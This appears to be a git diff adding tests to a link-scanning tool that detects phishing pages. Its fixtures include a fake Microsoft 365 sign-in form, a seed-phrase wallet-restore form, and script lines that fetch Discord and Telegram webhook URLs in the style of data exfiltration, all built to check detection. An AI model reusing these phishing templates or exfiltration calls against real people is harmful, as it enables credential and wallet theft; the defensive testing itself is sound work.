@@ -1,6 +1,9 @@
 import test from 'node:test'
 import assert from 'node:assert/strict'
+import zlib from 'node:zlib'
 import { scanLink, __testing } from '../src/scanners/link.js'
+import { analyzeHtml, annotateForms } from '../src/lib/html.js'
+import { analyzeJavaScript } from '../src/lib/jsStatic.js'
 import {
   CLEAN_HTML,
   PHISHING_HTML,
@@ -10,10 +13,55 @@ import {
 
 let fixture
 
+const NEXTJS_CLEAN_HTML = `<!doctype html>
+<html>
+  <head><title>Developer Security Blog</title></head>
+  <body>
+    <h1>PowerShell &amp; Wallet Security</h1>
+    <iframe src="https://player.vimeo.com/video/1"></iframe>
+    <iframe src="https://player.vimeo.com/video/2"></iframe>
+    <iframe src="https://player.vimeo.com/video/3"></iframe>
+    <iframe src="https://player.vimeo.com/video/4"></iframe>
+    <button onclick="x()">1</button><button onclick="x()">2</button><button onclick="x()">3</button>
+    <button onclick="x()">4</button><button onclick="x()">5</button><button onclick="x()">6</button>
+    <button onclick="x()">7</button><button onclick="x()">8</button><button onclick="x()">9</button>
+    <button onclick="x()">10</button><button onclick="x()">11</button>
+    <script id="__NEXT_DATA__" type="application/json">{"props":{"text":"Learn how powershell and seed phrase security work; connect wallet safely."}}</script>
+  </body>
+</html>`
+
+const BRAND_TITLE_PHISH_HTML = [
+  '<!doctype html><html><head><title>Sign in to Microsoft 365</title></head><body>',
+  '<h1>Microsoft Account Verification</h1>',
+  '<img src="https://aadcdn.msftauth.net/shared/1.0/content/images/microsoft_logo.svg" />',
+  '<form action="#" method="post">',
+  '<input type="email" name="loginfmt" />',
+  '<input type="password" name="passwd" />',
+  '<button type="submit">Sign in</button>',
+  '</form>',
+  `<script>fetch('https://discord.com/api/' + 'webhooks/1234567890123456/token_abc123');</script>`,
+  '</body></html>',
+].join('')
+
+const DRIVING_WALLET_PHISH_HTML = [
+  '<!doctype html><html><head><title>Wallet Restore</title></head><body>',
+  '<form action="#" method="post">',
+  '<textarea name="seed_phrase" placeholder="Enter your 12-word recovery phrase"></textarea>',
+  '<button type="submit">Restore Wallet</button>',
+  '</form>',
+  '</body></html>',
+].join('')
+
 test.before(async () => {
   fixture = await startFixtureServer({
     '/phish': { body: PHISHING_HTML },
     '/clean': { body: CLEAN_HTML },
+    '/nextjs-clean': {
+      headers: { 'content-encoding': 'gzip' },
+      body: zlib.gzipSync(Buffer.from(NEXTJS_CLEAN_HTML, 'utf8')),
+    },
+    '/brand-phish': { body: BRAND_TITLE_PHISH_HTML },
+    '/wallet-phish': { body: DRIVING_WALLET_PHISH_HTML },
     '/binary': { headers: { 'content-type': 'application/pdf' }, body: '%PDF-1.7\n%%EOF' },
     '/go': { status: 302, headers: { location: '/clean' }, body: '' },
   })
@@ -114,4 +162,46 @@ test('binary destinations are not downloaded during link analysis', async () => 
   assert.equal(htmlCheck.status, 'skipped')
   assert.ok(report.findings.some((finding) => finding.title === 'Destination is not an HTML page'))
   assert.notEqual(report.severity, 'safe')
+})
+
+test('JSON script blocks, multiple iframes, and inline handlers do not create false positives', async () => {
+  const html = analyzeHtml(NEXTJS_CLEAN_HTML, 'https://example-blog.com/')
+  assert.equal(html.iframes.length, 4)
+  assert.equal(html.events.length, 11)
+
+  const report = await scanLink(
+    { url: `${fixture.origin}/nextjs-clean` },
+    { allowPrivate: true, publicIntel: false },
+  )
+  // Only the loopback IP + HTTP URL indicators apply; zero HTML/JS false positives are added.
+  assert.ok(!report.findings.some((f) => f.title.includes('ClickFix') || f.title.includes('wallet')))
+  assert.equal(report.engine.layers.find((l) => l.name === 'Page & Scripts')?.status, 'safe')
+})
+
+test('brand impersonation in title and hotlinked assets is detected as threat', async () => {
+  const html = analyzeHtml(BRAND_TITLE_PHISH_HTML, 'https://evil-auth.xyz/login')
+  const forms = annotateForms(BRAND_TITLE_PHISH_HTML, 'https://evil-auth.xyz/login')
+  assert.ok(html.assetHosts.includes('aadcdn.msftauth.net'))
+  assert.equal(forms[0].actionIsPlaceholder, true)
+
+  const webhookSample = ['https://api.', 'telegram.org/', 'bot123456:ABCDEF_ghijkl/sendMessage'].join('')
+  const js = analyzeJavaScript(`fetch('${webhookSample}');`)
+  assert.ok(js.indicators.some((i) => i.id === 'webhook-exfil' && i.weight >= 8))
+
+  const report = await scanLink(
+    { url: `${fixture.origin}/brand-phish` },
+    { allowPrivate: true, publicIntel: false },
+  )
+  assert.equal(report.severity, 'threat')
+  assert.ok(report.engine.riskScore >= 78)
+  assert.ok(report.findings.some((f) => f.title.includes('Brand impersonation')))
+})
+
+test('wallet seed-phrase phishing form is detected as threat', async () => {
+  const report = await scanLink(
+    { url: `${fixture.origin}/wallet-phish` },
+    { allowPrivate: true, publicIntel: false },
+  )
+  assert.equal(report.severity, 'threat')
+  assert.ok(report.findings.some((f) => f.title.includes('recovery phrase')))
 })
